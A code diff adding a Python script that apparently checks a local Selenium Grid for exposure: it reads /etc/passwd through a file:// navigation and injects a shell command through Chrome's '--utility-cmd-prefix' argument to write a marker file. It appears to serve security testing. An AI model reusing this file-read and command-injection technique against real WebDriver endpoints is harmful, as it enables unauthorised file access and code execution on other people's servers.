@@ -1,0 +1,220 @@
+#!/usr/bin/python3
+import argparse
+import base64
+import json
+import os
+import socket
+import sys
+import time
+import urllib.error
+import urllib.request
+
+PORT = 4444
+MARKER = "/tmp/vs-selenium-marker"
+SHELL = (
+    "echo${IFS}vs-selenium-$((7*191))${IFS}by${IFS}$(id${IFS}-un)>" + MARKER
+    + ';exec${IFS}"$0"${IFS}"$@"'
+)
+BROWSER_PROCS = ("chromium-base", "chromedriver")
+
+
+def own_address():
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        s.connect(("192.0.2.1", 9))
+        return s.getsockname()[0]
+    finally:
+        s.close()
+
+
+class Client:
+    def __init__(self, host, user, password):
+        self.base = "http://%s:%d" % (host, PORT)
+        self.auth = None
+        if user is not None:
+            token = base64.b64encode(("%s:%s" % (user, password)).encode()).decode()
+            self.auth = "Basic " + token
+
+    def call(self, method, path, body=None, timeout=90):
+        data = None
+        headers = {}
+        if body is not None:
+            data = json.dumps(body).encode()
+            headers["Content-Type"] = "application/json; charset=utf-8"
+        if self.auth:
+            headers["Authorization"] = self.auth
+        req = urllib.request.Request(self.base + path, data=data, method=method, headers=headers)
+        try:
+            with urllib.request.urlopen(req, timeout=timeout) as resp:
+                return resp.status, resp.headers, resp.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as err:
+            return err.code, err.headers, err.read().decode("utf-8", "replace")
+
+
+def describe_refusal(status, headers):
+    challenge = headers.get("WWW-Authenticate", "")
+    if status == 401 and challenge.lower().startswith("basic"):
+        return "401 basic challenge"
+    return "%d unexpected" % status
+
+
+def value_of(text):
+    try:
+        return json.loads(text).get("value")
+    except (ValueError, AttributeError):
+        return None
+
+
+def wait_ready(client):
+    deadline = time.time() + 90
+    last = "no answer"
+    while time.time() < deadline:
+        try:
+            status, headers, text = client.call("GET", "/status", timeout=10)
+        except OSError as err:
+            last = "error %s" % err.__class__.__name__
+            time.sleep(1)
+            continue
+        if status != 200:
+            return False, describe_refusal(status, headers)
+        value = value_of(text) or {}
+        nodes = value.get("nodes") or []
+        if value.get("ready") is True:
+            return True, "200 ready, %d node" % len(nodes)
+        last = "200 not ready"
+        time.sleep(1)
+    return False, last
+
+
+def new_session(client, path, args):
+    caps = {
+        "capabilities": {
+            "alwaysMatch": {
+                "browserName": "chrome",
+                "goog:chromeOptions": {"args": args},
+            }
+        }
+    }
+    status, headers, text = client.call("POST", path, caps, timeout=120)
+    if status != 200:
+        return None, describe_refusal(status, headers)
+    value = value_of(text) or {}
+    sid = value.get("sessionId")
+    name = (value.get("capabilities") or {}).get("browserName")
+    if not sid:
+        return None, "200 no session id"
+    return sid, "200 %s session created" % name
+
+
+def delete_session(client, sid):
+    status, _, _ = client.call("DELETE", "/session/%s" % sid, timeout=60)
+    return "%d" % status
+
+
+def read_file(client, sid, path):
+    status, _, _ = client.call("POST", "/session/%s/url" % sid, {"url": "file://" + path}, timeout=60)
+    if status != 200:
+        return "navigate %d" % status
+    status, _, text = client.call("GET", "/session/%s/source" % sid, timeout=60)
+    if status != 200:
+        return "source %d" % status
+    source = value_of(text) or ""
+    wanted = ("root:x:0:0:", "seluser:x:1200:")
+    found = [w for w in wanted if w in source]
+    if len(found) == len(wanted):
+        return "file://%s has root:x:0:0 and seluser:x:1200" % path
+    return "file://%s content not returned" % path
+
+
+def read_marker(wait):
+    deadline = time.time() + wait
+    while True:
+        try:
+            with open(MARKER) as handle:
+                content = handle.read().strip()
+            if content:
+                return content
+        except OSError:
+            pass
+        if time.time() >= deadline:
+            return None
+        time.sleep(0.5)
+
+
+def browser_running():
+    for entry in os.listdir("/proc"):
+        if not entry.isdigit():
+            continue
+        try:
+            with open("/proc/%s/cmdline" % entry, "rb") as handle:
+                argv0 = handle.read().split(b"\0")[0].decode("utf-8", "replace")
+        except OSError:
+            continue
+        if os.path.basename(argv0) in BROWSER_PROCS:
+            return True
+    return False
+
+
+def cleanup():
+    try:
+        os.remove(MARKER)
+    except OSError:
+        pass
+    deadline = time.time() + 30
+    while browser_running() and time.time() < deadline:
+        time.sleep(0.5)
+    left = []
+    if browser_running():
+        left.append("browser process")
+    if os.path.exists(MARKER):
+        left.append("marker")
+    return "left " + ", ".join(left) if left else "no browser process, no marker"
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument("--user")
+    parser.add_argument("--password", default="")
+    opts = parser.parse_args()
+
+    host = own_address()
+    client = Client(host, opts.user, opts.password)
+    print("client: %s" % ("basic auth" if opts.user is not None else "anonymous"))
+    print("target: non-loopback %s" % ("no" if host.startswith("127.") else "yes"))
+
+    try:
+        os.remove(MARKER)
+    except OSError:
+        pass
+
+    ready, line = wait_ready(client)
+    print("status: %s" % line)
+
+    sid = None
+    try:
+        sid, line = new_session(client, "/session", ["--headless=new"])
+        print("session: %s" % line)
+        if sid:
+            print("file-read: %s" % read_file(client, sid, "/etc/passwd"))
+    finally:
+        if sid:
+            print("session-delete: %s" % delete_session(client, sid))
+
+    sid = None
+    try:
+        sid, line = new_session(
+            client, "/wd/hub/session", ["--headless=new", "--utility-cmd-prefix=/bin/sh -c " + SHELL]
+        )
+        print("exec-session: %s" % line)
+        marker = read_marker(20 if sid else 4)
+        print("marker: %s" % (marker if marker else "absent"))
+    finally:
+        if sid:
+            print("exec-session-delete: %s" % delete_session(client, sid))
+
+    print("cleanup: %s" % cleanup())
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
